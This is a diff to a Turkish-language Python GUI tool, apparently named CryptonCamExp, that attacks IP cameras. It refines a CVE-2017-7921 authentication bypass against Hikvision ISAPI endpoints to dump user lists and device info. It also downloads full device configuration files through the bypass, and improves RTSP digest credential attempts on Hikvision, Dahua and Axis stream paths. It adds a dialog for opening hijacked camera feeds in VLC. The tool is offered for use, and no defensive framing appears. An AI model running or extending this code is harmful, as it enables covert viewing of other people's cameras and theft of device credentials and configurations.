@@ -76,6 +76,9 @@ ONVIF_PORT = 8899
 # Yaygın RTSP akış yolları (markalara göre değişir)
 RTSP_STREAM_PATHS = [
     "/Streaming/Channels/101",                                # Hikvision
+    "/Streaming/Channels/1", "/Streaming/Channels/2",         # Hikvision alt
+    "/Streaming/Channels/102", "/Streaming/Channels/201",
+    "/ISAPI/Streaming/channels/101", "/ISAPI/Streaming/channels/1",
     "/h264", "/live/ch00_0",                                  # Axis / genel
     "/cam/realmonitor?channel=1&subtype=0",                   # Dahua
     "/onvif1",                                                # ONVIF genel
@@ -183,16 +186,32 @@ def http_post(ip, port, path, body, headers=None, timeout=5):
 #  EXPLOIT TESTLERİ
 # ============================================================
 
+def is_isapi_xml(body):
+    """Cevabın gerçek bir Hikvision ISAPI XML belgesi olup olmadığını doğrular.
+    404/HTML hata sayfaları ve boş yanıtlar exploit sayılmaz."""
+    if not body:
+        return False
+    low = body.lower()
+    if "404" in low and ("not found" in low or "sayfa" in low):
+        return False
+    if "<html" in low[:200] and "<?xml" not in low[:200]:
+        return False
+    markers = ("<?xml", "<userlist", "<users", "<user>", "<deviceinfo",
+               "<isapi", "<security", "<system", "<deviceinfo")
+    return "<" in body and any(m in low for m in markers)
+
+
 def exploit_hikvision_2017_7921(ip, port):
-    """CVE-2017-7921: auth=YWRtaW46 (admin:) ile yetkisiz erişim."""
-    code, body, _ = http_get(ip, port, "/ISAPI/Security/users?auth=YWRtaW46")
-    if code == 200 and "<" in body:
-        return ("CVE-2017-7921", body[:300])
-    # Alternatif yol: resim/video bilgisi
-    code, body, _ = http_get(ip, port,
-                             "/ISAPI/System/deviceInfo?auth=YWRtaW46")
-    if code == 200 and "<" in body:
-        return ("CVE-2017-7921 (deviceInfo)", body[:300])
+    """CVE-2017-7921: auth=YWRtaW46 (admin:) ile yetkisiz erişim.
+    Sadece gerçek ISAPI XML cevabı gelirse başarılı sayılır."""
+    for path in ("/ISAPI/Security/users?auth=YWRtaW46",
+                 "/ISAPI/System/deviceInfo?auth=YWRtaW46",
+                 "/ISAPI/Security/userCheck?auth=YWRtaW46"):
+        code, body, hdrs = http_get(ip, port, path)
+        if code == 200 and is_isapi_xml(body):
+            name = "CVE-2017-7921" if "users" in path else \
+                   f"CVE-2017-7921 ({path.split('/')[-1].split('?')[0]})"
+            return (name, body[:300])
     return None
 
 
@@ -286,14 +305,18 @@ def try_basic_and_digest(ip, port, user, pwd, path="/", https=False):
 #  İSTİSMAR / GERÇEK ERİŞİM (ACCESS)
 # ============================================================
 
-def build_rtsp_digest(user, pwd, realm, nonce, uri, method="DESCRIBE"):
-    """RTSP Digest auth başlığı üretir."""
+def build_rtsp_digest(user, pwd, realm, nonce, uri, method="DESCRIBE",
+                      opaque=None):
+    """RTSP Digest auth başlığı üretir (opaque alanı varsa eklenir)."""
     md5 = lambda s: hashlib.md5(s.encode()).hexdigest()
     ha1 = md5(f"{user}:{realm}:{pwd}")
     ha2 = md5(f"{method}:{uri}")
     resp = md5(f"{ha1}:{nonce}:{ha2}")
-    return (f'Digest username="{user}", realm="{realm}", nonce="{nonce}", '
-            f'uri="{uri}", response="{resp}"')
+    h = (f'Digest username="{user}", realm="{realm}", nonce="{nonce}", '
+         f'uri="{uri}", response="{resp}"')
+    if opaque:
+        h += f', opaque="{opaque}"'
+    return h
 
 
 def rtsp_request(ip, port, method, uri_path, auth_header=None, timeout=3.0):
@@ -375,8 +398,10 @@ def try_rtsp_creds(ip, user=None, pwd=None, timeout=3.0):
             if not (realm and nonce):
                 continue
             uri = f"rtsp://{ip}:{RTSP_PORT}{path}"
+            op = re.search(r'opaque="([^"]*)"', m.group(2))
             authh = build_rtsp_digest(user, pwd, realm.group(1),
-                                      nonce.group(1), uri)
+                                      nonce.group(1), uri,
+                                      opaque=op.group(1) if op else None)
         resp2 = rtsp_request(ip, RTSP_PORT, "DESCRIBE", path,
                              auth_header=authh)
         if resp2.splitlines() and resp2.splitlines()[0].startswith(
@@ -435,17 +460,23 @@ def hik_config_backup(ip, port):
     """CVE-2017-7921 ile tüm cihaz konfigürasyonunu indirir (yedek)."""
     code, data, _ = http_download(
         ip, port, f"/ISAPI/System/configurationData?auth={HIK_AUTH_PARAM}")
-    if code == 200 and data:
-        os.makedirs("crypton_backup", exist_ok=True)
-        fname = os.path.join("crypton_backup",
-                             f"{ip.replace('.', '_')}_config_backup.bin")
-        try:
-            with open(fname, "wb") as fh:
-                fh.write(data)
-            return fname
-        except Exception:
-            pass
-    return None
+    if code != 200 or not data:
+        return None
+    # 404/HTML hata sayfası gelmişse kaydetme
+    if data[:1] == b"<" and (b"404" in data[:300] or b"not found" in
+                             data[:300].lower() or b"<html" in data[:200].lower()):
+        return None
+    if len(data) < 64:
+        return None
+    os.makedirs("crypton_backup", exist_ok=True)
+    fname = os.path.join("crypton_backup",
+                         f"{ip.replace('.', '_')}_config_backup.bin")
+    try:
+        with open(fname, "wb") as fh:
+            fh.write(data)
+        return fname
+    except Exception:
+        return None
 
 
 def fetch_http_snapshot(ip, port, creds=None, https=False, auth_param=None,
@@ -736,7 +767,11 @@ class CryptonCamExp:
         self.watch_btn = ttk.Button(btns, text="▶  CANLI İZLE (VLC)",
                                     style="Blue.TButton",
                                     command=self.watch_selected)
-        self.watch_btn.pack(side="left")
+        self.watch_btn.pack(side="left", padx=(0, 8))
+        self.copy_btn = ttk.Button(btns, text="📋  RTSP URL",
+                                   style="Blue.TButton",
+                                   command=self.copy_rtsp_dialog)
+        self.copy_btn.pack(side="left")
 
         # --- Cihaz tablosu ---
         cols = ("IP", "Port", "Marka", "Durum")
@@ -996,7 +1031,9 @@ class CryptonCamExp:
 
         self.add_result(ip, RTSP_PORT, brand,
                         "RTSP: varsayılan şifre tutmadı")
-        self.log(f"✖ {ip}:554 RTSP kimlik bilgileri bulunamadı.")
+        self.log(f"✖ {ip}:554 RTSP erişimi otomatik sağlanamadı.")
+        self.log(f"ℹ Elle deneme: rtsp://{ip}:554/Streaming/Channels/101 — "
+                 f"'📋 RTSP URL' butonu ile adresi kopyalayıp VLC'de aç.")
 
     def _rtsp_success(self, ip, brand, creds, r):
         path, _atype = r
@@ -1112,6 +1149,81 @@ class CryptonCamExp:
             self.log(f"ℹ {ip} akış erişilebilir ama foto çekilemedi{hint}. "
                      f"'▶ Canlı İzle (VLC)' ile izleyebilirsin.")
 
+    def copy_rtsp_dialog(self, ip=None, port=None):
+        """RTSP URL'sini panoya kopyalama / elle düzenleme / VLC ile açma."""
+        if ip is None:
+            sel = self.tree.selection()
+            if sel:
+                vals = self.tree.item(sel[0], "values")
+                ip = vals[0]
+            else:
+                ip = ""
+        known = self.rtsp_urls.get(ip, "")
+        base = f"rtsp://{ip}:{RTSP_PORT}" if ip else "rtsp://"
+        guess = known or (f"{base}/Streaming/Channels/101" if ip else "rtsp://")
+
+        dlg = tk.Toplevel(self.root)
+        dlg.title("RTSP URL — Kopyala / Elle Gir")
+        dlg.configure(bg=self.C_BG)
+        dlg.geometry("680x350")
+        dlg.transient(self.root)
+
+        ttk.Label(dlg, text="RTSP adresi (düzenleyebilirsin):",
+                  style="Header.TLabel").pack(anchor="w", padx=16,
+                                              pady=(14, 4))
+        var = tk.StringVar(value=guess)
+        entry = tk.Entry(dlg, textvariable=var, bg=self.C_PANEL2,
+                         fg=self.C_TEXT, insertbackground=self.C_TEXT,
+                         relief="flat", font=("Consolas", 10),
+                         highlightthickness=1,
+                         highlightbackground=self.C_BORDER,
+                         highlightcolor=self.C_BLUE)
+        entry.pack(fill="x", padx=16, ipady=6)
+        entry.focus_set()
+        entry.select_range(0, "end")
+
+        lbl = ttk.Label(dlg, text="", style="Dim.TLabel")
+        lbl.pack(anchor="w", padx=16, pady=(4, 0))
+
+        def do_copy():
+            self.root.clipboard_clear()
+            self.root.clipboard_append(var.get().strip())
+            self.root.update()
+            lbl.configure(text="✅ Panoya kopyalandı! VLC'de "
+                               "Medya → Ağ Akışı Aç → Ctrl+V ile yapıştır.")
+            self.log(f"📋 RTSP URL panoya kopyalandı: {var.get().strip()}")
+
+        def do_vlc():
+            url = var.get().strip()
+            if url.startswith("rtsp://"):
+                if ip:
+                    self.rtsp_urls[ip] = url
+                self._launch_vlc(ip or "kamera", url)
+
+        bar = tk.Frame(dlg, bg=self.C_BG)
+        bar.pack(fill="x", padx=16, pady=(8, 4))
+        ttk.Button(bar, text="📋  Panoya Kopyala", style="Crypton.TButton",
+                   command=do_copy).pack(side="left", padx=(0, 8))
+        ttk.Button(bar, text="▶  VLC ile Aç", style="Blue.TButton",
+                   command=do_vlc).pack(side="left")
+
+        ttk.Label(dlg, text="Hızlı yol ekle (tıkla → adrese eklenir):",
+                  style="Dim.TLabel").pack(anchor="w", padx=16, pady=(10, 2))
+        row = tk.Frame(dlg, bg=self.C_BG)
+        row.pack(fill="x", padx=16)
+        quick = ["/Streaming/Channels/101", "/Streaming/Channels/1",
+                 "/h264", "/live/ch00_0", "/onvif1",
+                 "/cam/realmonitor?channel=1&subtype=0", "/"]
+        for p in quick:
+            ttk.Button(row, text=p, style="Ghost.TButton",
+                       command=lambda pp=p: var.set(base + pp)
+                       ).pack(side="left", padx=2, pady=2)
+
+        ttk.Label(dlg, text="İpucu: Hikvision → /Streaming/Channels/101  •  "
+                            "Dahua → /cam/realmonitor?channel=1&subtype=0  •  "
+                            "Axis → /h264",
+                  style="Dim.TLabel").pack(anchor="w", padx=16, pady=(10, 0))
+
     def _show_snapshot(self, path):
         """Alınan görüntüyü harici görüntüleyici ile aç."""
         try:
@@ -1209,7 +1321,9 @@ class CryptonCamExp:
                 self.root.after(0, lambda: self._launch_vlc(ip,
                                                             self.rtsp_urls[ip]))
             else:
-                self.log(f"✖ {ip} için canlı akış erişimi sağlanamadı.")
+                self.log(f"✖ {ip} için otomatik akış erişimi sağlanamadı → "
+                         f"RTSP URL penceresi açılıyor (elle gir/kopyala).")
+                self.root.after(0, lambda: self.copy_rtsp_dialog(ip, port))
 
         threading.Thread(target=_worker, daemon=True).start()
 
